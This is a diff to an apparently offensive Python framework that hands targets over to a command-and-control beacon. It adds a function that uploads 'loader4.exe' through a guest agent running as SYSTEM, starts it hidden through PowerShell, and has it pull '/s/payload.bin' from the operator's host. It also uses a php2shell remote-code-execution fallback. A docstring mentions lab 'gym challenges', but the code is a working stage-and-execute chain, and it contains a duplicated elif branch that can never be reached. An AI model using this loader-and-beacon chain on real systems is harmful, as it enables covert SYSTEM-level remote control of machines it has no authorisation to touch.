@@ -458,13 +458,25 @@ def _handoff_worker(
                 _mark_status(target, sessions_dir, "failed")
                 return
             rce_session = None
-            if open_shell(target, lhost=str(payload.get("lhost", "127.0.0.1") or "127.0.0.1")) is None:
+            shell_spec = open_shell(target, lhost=str(payload.get("lhost", "127.0.0.1") or "127.0.0.1"))
+            if shell_spec is None:
                 rce_session = _php2shell_session_for(target, payload=payload)
                 if rce_session is None:
                     tlog(f"[handoff] no exec-capable shell or php2shell RCE for {target}; cannot deliver beacon")
                     _mark_status(target, sessions_dir, "failed")
                     return
                 tlog(f"[handoff] php2shell HTTP RCE session confirmed on {target}")
+            elif "windows" in [str(platform).lower() for platform in (shell_spec.platforms or [])]:
+                _deploy_windows_beacon_winbox(payload, tlog, sessions_dir, target)
+                return
+            elif "windows" in [str(platform).lower() for platform in (shell_spec.platforms or [])]:
+                tlog(
+                    f"[handoff] {target} is a Windows foothold ({shell_spec.id}); "
+                    "blacksandbeacon is ELF-only — deploy the stage-1/2 chain instead: "
+                    "apt_chain apt_compressloader_beacon"
+                )
+                _mark_status(target, sessions_dir, "manual")
+                return
         except Exception as exc:
             tlog(f"[handoff] shell open for {target} failed: {exc}")
             _mark_status(target, sessions_dir, "failed")
@@ -493,6 +505,69 @@ def _handoff_worker(
     except Exception as exc:
         tlog(f"[handoff] beacon handoff for {target} failed: {exc}")
         _mark_status(target, sessions_dir, "failed")
+
+
+def _deploy_windows_beacon_winbox(
+    payload: dict,
+    tlog: Callable[[str], None],
+    sessions_dir: Path,
+    target: str,
+) -> None:
+    """Deploy the stage-1/2 Windows beacon over the WinBox guest agent.
+
+    The guest agent runs as SYSTEM, so the detached loader (and the
+    beacon it reflects in memory) inherits SYSTEM — the identity
+    evidence the gym challenges ask for. Requires the staged artefacts
+    from ``apt_chain apt_compressloader_beacon`` (sessions/loader4.exe).
+
+    Args:
+        payload: Live payload.json mapping (lhost, http_port).
+        tlog: Log callback.
+        sessions_dir: Sessions directory (status markers).
+        target: Target address.
+    """
+    from pathlib import Path as _Path
+
+    from modules import winbox_gym
+
+    loader = _Path("sessions") / "loader4.exe"
+    if not loader.exists():
+        tlog("[handoff] sessions/loader4.exe not staged; run: apt_chain apt_compressloader_beacon")
+        _mark_status(target, sessions_dir, "manual")
+        return
+    lhost = str(payload.get("lhost", "") or "")
+    http_port = str(payload.get("http_port", 8080) or 8080)
+    if not lhost:
+        tlog("[handoff] payload lhost empty; cannot stage beacon delivery")
+        _mark_status(target, sessions_dir, "failed")
+        return
+    tlog("[handoff] uploading loader over VirtIO-FS (guest agent runs as SYSTEM)")
+    upload = winbox_gym.run_cli(["upload", str(loader)], timeout=180)
+    if not upload.get("ok"):
+        tlog(f"[handoff] loader upload failed: {str(upload.get('output'))[-200:]}")
+        _mark_status(target, sessions_dir, "failed")
+        return
+    launch = winbox_gym.run_cli(
+        [
+            "exec", "--timeout", "120", "powershell", "-c", "Start-Process",
+            "Z:\\loader4.exe", "-ArgumentList",
+            f"{lhost},{http_port},/s/payload.bin,2", "-WindowStyle", "Hidden",
+        ],
+        timeout=180,
+    )
+    if not launch.get("ok"):
+        tlog(f"[handoff] loader launch failed: {str(launch.get('output'))[-200:]}")
+        _mark_status(target, sessions_dir, "failed")
+        return
+    tlog(f"[handoff] loader detached as SYSTEM; beacon pulls /s/payload.bin from {lhost}:{http_port}")
+    verify = winbox_gym.run_cli(["exec", "--timeout", "60", "tasklist"], timeout=120)
+    running = "loader4.exe" in str(verify.get("output") or "").lower()
+    if running:
+        tlog("[handoff] loader4.exe confirmed running on the guest (SYSTEM)")
+        _mark_status(target, sessions_dir, "deployed")
+    else:
+        tlog("[handoff] loader not visible yet — check-in may still land (stage wrap + fetch take a moment)")
+        _mark_status(target, sessions_dir, "pending")
 
 
 def _mark_status(target: str, sessions_dir: Path, status: str, client_id: str = "") -> None:
